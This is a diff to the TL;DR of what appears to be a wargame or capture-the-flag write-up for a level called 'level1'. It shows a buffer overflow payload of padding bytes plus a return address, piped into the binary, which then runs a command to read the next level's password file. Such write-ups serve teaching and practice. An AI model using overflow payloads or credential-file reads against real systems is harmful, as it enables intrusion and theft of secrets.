@@ -15,13 +15,7 @@
 ## TL;DR:
 
 ```bash
-printf 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x44\x84\x04\x08\n' > /tmp/a
-cat /tmp/a - | ./level1
-```
-
-And inside the program:
-```bash
-cat /home/user/level2/.pass
+((printf 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x44\x84\x04\x08\n'; cat) | ./level1) <<< 'cat /home/user/level2/.pass'
 ```
 
 <br>
